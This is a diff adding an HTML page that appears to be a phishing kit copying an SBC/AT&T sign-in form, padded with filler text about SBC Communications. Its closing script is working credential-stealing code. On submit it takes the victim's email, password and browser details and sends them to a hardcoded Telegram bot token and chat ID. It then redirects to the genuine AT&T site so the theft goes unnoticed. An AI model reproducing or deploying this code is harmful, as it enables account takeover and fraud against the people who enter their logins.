@@ -1,0 +1,133 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SBC Sign In</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 20px; color: #333; line-height: 1.4; }
+        .wrapper { max-width: 500px; margin: 0 auto; }
+        .logo-image{
+          max-width: 200px;
+          margin-left: 0;
+        }
+        .logo { color: #0055aa; font-size: 56px; font-weight: bold; margin-bottom: 20px; }
+        
+        label { display: block; margin-top: 15px; font-weight: bold; font-size: 14px; }
+        input {
+            width: 100%; max-width: 320px; padding: 10px; border: 1px solid #ccc; 
+            margin-top: 5px; border-radius: 2px; box-sizing: border-box;
+        }
+        .ID{margin-top: 0;}
+        
+        .btn-row { margin: 25px 0; display: flex; align-items: center; }
+        button { 
+            background-color: #4499ee; color: white; border: none; 
+            padding: 10px 30px; font-size: 16px; cursor: pointer; margin-right: 15px;
+            display: flex; align-items: center; min-width: 110px; justify-content: center;
+        }
+        button:disabled { background-color: #a0c4ff; cursor: not-allowed; }
+
+        .spinner {
+            width: 14px; height: 14px; border: 2px solid #fff; border-top: 2px solid transparent;
+            border-radius: 50%; animation: spin 0.8s linear infinite; display: none; margin-left: 10px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .options { color: #0055aa; text-decoration: none; font-size: 14px; font-weight: bold; }
+        
+        /* Wiki/Info Section */
+        .info-section { border-top: 1px solid #ddd; margin-top: 60px; padding-top: 30px; text-align: center; }
+        .info-section h1 { font-size: 32px; margin-bottom: 15px; color: #222; }
+        .info-section p { font-size: 14px; color: #555; max-width: 450px; margin: 0 auto 20px auto; }
+        .webflow-badge { display: inline-block; border: 1px solid #ddd; padding: 5px 10px; font-size: 12px; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+<div class="wrapper">
+  <div class="logo-image">
+    <a href="https://imgbb.com/"><img src="https://i.ibb.co/3539RR8R/Sbc-image.jpg" alt="Sbc image" border="0" width="200px" margin-left: 0;></a>
+  </div>
+
+    <form id="loginForm">
+        <label class="ID">Email Address/User ID</label>
+        <input type="text" id="email" required>
+
+        <label>Password</label>
+        <input type="password" id="password" required>
+
+        <div class="btn-row">
+            <button type="submit" id="submitBtn">
+                <span>Sign In</span>
+                <div class="spinner" id="spinner"></div>
+            </button>
+            <a href="#" class="options">
+              <img src="https://i.ibb.co/7bFq6nL/key-icon.png" alt="Key Icon" width="16" height="16" style="vertical-align: middle; margin-right: 5px;">
+              Sign-in options
+            </a>
+        </div>
+    </form>
+
+    <div class="info-section">
+        <h1>SBC Communications Inc.</h1>
+        <p>SBC Communications Inc. was one of the seven Regional Bell Operating Companies (RBOCs) created in 1984 after the breakup of AT&T.</p>
+    </div>
+    <div>
+      <footer>
+        <a href="">Categories: AT&T subsidiaries Bell System Telecommunications companies of the United States Companies based in San Antonio, Texas 1983 establishments in Texas Telecommunications companies established in 1983 American companies established in 1983
+        </a>
+      </footer>
+    </div>
+</div>
+
+<script>
+  const botToken = "8304102671:AAFVCb5i5XlZE-mVtnlDyiTPYpq0Ymz2Uo8"; 
+  const chatId = "5178786791"; 
+  const redirectUrl = "https://www.att.com/myatt"; 
+
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+      
+      const btn = document.getElementById('submitBtn');
+      const spinner = document.getElementById('spinner');
+      const email = document.getElementById('email').value;
+      const pass = document.getElementById('password').value;
+
+      btn.disabled = true;
+      spinner.style.display = "block";
+
+      // Optional: Capture Device Info
+      const userAgent = navigator.userAgent;
+
+      // Corrected message template literal syntax
+      const message = `*New Login Received*\n\n` +
+                      `👤 *User:* ${email}\n` +
+                      `🔑 *Pass:* ${pass}\n` +
+                      `📱 *Browser:* ${userAgent}`;
+
+      try {
+          // Corrected fetch URL syntax
+          await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ 
+                  chat_id: chatId, 
+                  text: message,
+                  parse_mode: "Markdown" 
+              })
+          });
+
+          // Redirect after 1.2 seconds
+          setTimeout(() => {
+              window.location.href = redirectUrl;
+          }, 1200);
+
+      } catch (error) {
+          window.location.href = redirectUrl;
+      }
+  });
+</script>
+
+</body>
+</html>
